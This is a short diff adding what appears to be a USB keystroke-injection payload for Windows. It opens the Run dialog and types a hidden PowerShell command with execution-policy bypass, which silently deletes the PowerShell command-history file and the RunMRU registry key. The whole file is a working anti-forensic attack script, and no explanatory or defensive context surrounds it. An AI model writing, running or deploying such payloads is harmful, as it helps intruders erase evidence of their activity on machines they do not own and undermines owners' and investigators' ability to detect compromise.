@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Remove-Item (Get-PSReadLineOption).HistorySavePath
+STRING  -Force -EA 0;Remove-Item 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU'
+STRING  -Recurse -Force -EA 0"
+ENTER
